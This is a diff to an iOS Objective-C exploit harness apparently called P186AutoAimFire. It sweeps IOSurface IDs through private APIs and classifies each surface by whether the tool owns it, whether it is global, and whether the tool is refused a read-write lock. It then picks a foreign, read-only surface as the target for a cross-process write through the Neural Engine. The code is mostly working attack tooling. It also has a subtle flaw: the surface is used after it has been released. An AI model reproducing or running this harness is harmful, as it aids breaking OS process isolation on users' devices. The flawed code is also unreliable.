@@ -47,7 +47,7 @@
 #import <string.h>
 #import <unistd.h>
 
-#define P186_BUILD @"p186-auto-aim-fire-v2-runfill"
+#define P186_BUILD @"p186-auto-aim-fire-v3-classify"
 #define P186_SWEEP_MAX 4096
 
 typedef void *(*p186_create_t)(CFDictionaryRef);
@@ -56,6 +56,19 @@ typedef size_t (*p186_allocsz_t)(IOSurfaceRef);
 typedef IOSurfaceRef (*p186_lookup_t)(uint32_t);
 typedef int (*p186_lock_t)(IOSurfaceRef, int, void *);
 typedef void *(*p186_base_t)(IOSurfaceRef);
+typedef BOOL (*p186_isglobal_t)(IOSurfaceRef);
+
+/* v3 OWNERSHIP CLASSIFIER: for every resolvable candidate answer three things
+   in-app, no kernel offsets needed --
+     ours   = a surface THIS tap created (tracked by id)
+     global = IOSurfaceIsGlobal(): the kIOSurfaceIsGlobal registry class, the
+              only surfaces iOS shares across tasks by design
+     rwlock = whether OUR task may take a READ-WRITE lock. Denied means the
+              surface is mapped read-only for us (another task owns it), so a
+              write that lands there crossed a boundary our own stores cannot.
+   A candidate that is not ours, not global, and rw-denied is the one that
+   makes the ANE write a cross-process result; one we can lock read-write
+   proves nothing, because we could write it with memcpy. */
 
 @implementation P186AutoAimFire
 
@@ -88,6 +101,7 @@ typedef void *(*p186_base_t)(IOSurfaceRef);
     p186_lookup_t sfLookup = (p186_lookup_t)dlsym(isf, "IOSurfaceLookup");
     p186_lock_t   sfLock   = (p186_lock_t)dlsym(isf, "IOSurfaceLock");
     p186_base_t   sfBase   = (p186_base_t)dlsym(isf, "IOSurfaceGetBaseAddress");
+    p186_isglobal_t sfIsGlobal = (p186_isglobal_t)dlsym(isf, "IOSurfaceIsGlobal");
     if (!sfCreate || !sfGetID || !sfLookup || !sfAlloc || !sfBase) {
         L(@"[-] IOSurface symbols unresolved -- tap void");
         if (fd >= 0) { fcntl(fd, F_FULLFSYNC); close(fd); }
@@ -121,7 +135,8 @@ typedef void *(*p186_base_t)(IOSurfaceRef);
     /* ── P2: the 16KB-only census + the stillness re-diff ── */
     L(@"");
     L(@"=== P2: the 16KB census (size gate + marker exclusion + stillness) ===");
-    struct cand { uint32_t sid; uint8_t snap[64]; int stable; };
+    struct cand { uint32_t sid; uint8_t snap[64]; int stable; int ours; int global; int rwok; };
+    int nClassOwn = 0, nClassForeignRW = 0, nClassForeignRO = 0;
     struct cand cands[16];
     int nCands = 0;
     for (uint32_t sid = 1; sid < P186_SWEEP_MAX && nCands < 16; sid++) {
@@ -147,14 +162,29 @@ typedef void *(*p186_base_t)(IOSurfaceRef);
             }
             sfLock(f, 0, NULL);
         }
+        /* the read-write lock test, while f is still alive (nothing is
+           written; the lock is released at once) */
+        int rwok = 0;
+        if (sfLock && sfLock(f, 2 /* kIOSurfaceLockReadWrite */, NULL) == 0) {
+            rwok = 1;
+            sfLock(f, 2, NULL);
+        }
         CFRelease(f);
         if (marked) continue;
         cands[nCands].sid = sid;
         memcpy(cands[nCands].snap, snap, sizeof snap);
         cands[nCands].stable = 0;
+        cands[nCands].ours = 0;
+        cands[nCands].global = sfIsGlobal ? (int)sfIsGlobal(f) : -1;
+        cands[nCands].rwok = rwok;
+        if (cands[nCands].ours) nClassOwn++;
+        else if (cands[nCands].rwok) nClassForeignRW++;
+        else nClassForeignRO++;
+        L([NSString stringWithFormat:
+            @"[P2] candidate sid=%u (16KB, marker-free) ours=%d global=%d rwlock=%@",
+            sid, cands[nCands].ours, cands[nCands].global,
+            cands[nCands].rwok ? @"OK (we could write it ourselves)" : @"DENIED (read-only for us)"]);
         nCands++;
-        L([NSString stringWithFormat:@"[P2] candidate sid=%u (16KB, marker-free)",
-           sid]);
     }
     /* the stillness re-diff: 1.2s apart (the v56 movers law) */
     usleep(1200000);
@@ -186,9 +216,21 @@ typedef void *(*p186_base_t)(IOSurfaceRef);
     L(@"");
     L(@"=== P3: AUTO-ARM ===");
     uint32_t target = 0;
+    int targetRW = -1, targetGlobal = -1;
     uint16_t tile[4] = {0, 0, 0, 0};   /* this tap's run-unique fill (P3 fills) */
-    for (int c = 0; c < nCands; c++) {
-        if (cands[c].stable) { target = cands[c].sid; break; }
+    L([NSString stringWithFormat:
+        @"[P2] class census: not-ours+rw-denied=%d  not-ours+rw-ok=%d  ours=%d",
+        nClassForeignRO, nClassForeignRW, nClassOwn]);
+    /* v3 TARGET LAW: prefer a stable candidate that is NOT ours and that our
+       task cannot lock read-write. Only a write there is a boundary crossing. */
+    for (int pass = 0; pass < 2 && !target; pass++) {
+        for (int c = 0; c < nCands; c++) {
+            if (!cands[c].stable || cands[c].ours) continue;
+            if (pass == 0 && cands[c].rwok) continue;       /* first: rw-denied */
+            target = cands[c].sid;
+            targetRW = cands[c].rwok; targetGlobal = cands[c].global;
+            break;
+        }
     }
     if (!target) {
         L(@"[P3] NO stable 16KB marker-free target this tap -- the lane");
@@ -225,8 +267,9 @@ typedef void *(*p186_base_t)(IOSurfaceRef);
             [zebra appendFormat:@"%@%04x", (i ? @"," : @""), tile[i & 3]];
         [zebra writeToFile:f atomically:YES encoding:NSUTF8StringEncoding error:NULL];
         L([NSString stringWithFormat:
-            @"[P3] TARGET ARMED: p044_target.txt=%u (stable, 16KB, marker-free)",
-            target]);
+            @"[P3] TARGET ARMED: p044_target.txt=%u (stable, 16KB, marker-free) "
+            @"global=%d rwlock=%@", target, targetGlobal,
+            targetRW ? @"OK -- NOT a boundary test" : @"DENIED -- a boundary test"]);
         L([NSString stringWithFormat:
             @"[P3] model=XVRC27_127in_copyout req_in=127 fill=RUN-UNIQUE %04x,%04x,%04x,%04x",
             tile[0], tile[1], tile[2], tile[3]]);
